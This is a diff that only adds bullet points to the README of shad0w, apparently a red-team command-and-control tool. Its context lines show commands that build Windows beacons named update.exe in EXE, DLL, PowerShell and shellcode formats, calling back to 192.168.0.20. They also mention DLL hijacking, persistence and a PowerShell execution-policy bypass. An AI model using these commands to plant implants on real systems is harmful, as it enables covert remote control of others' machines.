@@ -163,7 +163,7 @@ To compile the beacon in debug mode, use the -d flag.
 
 ### Examples
 
-Generate a secure staged beacon in EXE format.
+* Generate a secure staged beacon in EXE format.
 
 ```
 shad0w beacon -p x64/windows/secure -H 192.168.0.20 -f exe -o update-staged.exe
@@ -177,7 +177,7 @@ It may work on other systems as well.
 [+] Created update.exe (340992 bytes)
 ```
 
-Generate a secure static beacon in EXE format.
+* Generate a secure static beacon in EXE format.
 
 ```
 shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f exe -o update.exe
@@ -194,7 +194,7 @@ exploits, etc, staged payloads are recommended as they are much smaller and easi
 [+] Created update.exe (673792 bytes)
 ```
 
-Generate a secure static beacon in DLL format.  
+* Generate a secure static beacon in DLL format.  
 Size: 753648 bytes  
 This payload can be used for persistence or DLL hijacking.
 
@@ -211,7 +211,7 @@ C:\Users\lee\Downloads>rundll32 update.dll,x
 You will see a pop-up error message. If you click on OK, you will lose your beacon.  
 This execution method is just for testing the payload and is not for use in the real world. 
 
-Generate a secure static beacon in PowerShell format.  
+* Generate a secure static beacon in PowerShell format.  
 Size: 3263906 bytes
 
 ```
@@ -225,14 +225,14 @@ C:\Users\lee\Downloads>powershell -nop -exec bypass
 PS C:\Users\lee\Downloads>.\update.ps1
 ```
 
-Generate a secure static beacon in ShellCode format.  
+* Generate a secure static beacon in ShellCode format.  
 Size: 661664 bytes
 
 ```
 shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f raw -o update.bin
 ```
 
-Generate a secure staged beacon in ShellCode format.  
+* Generate a secure staged beacon in ShellCode format.  
 Size: 336080 bytes
 
 ```
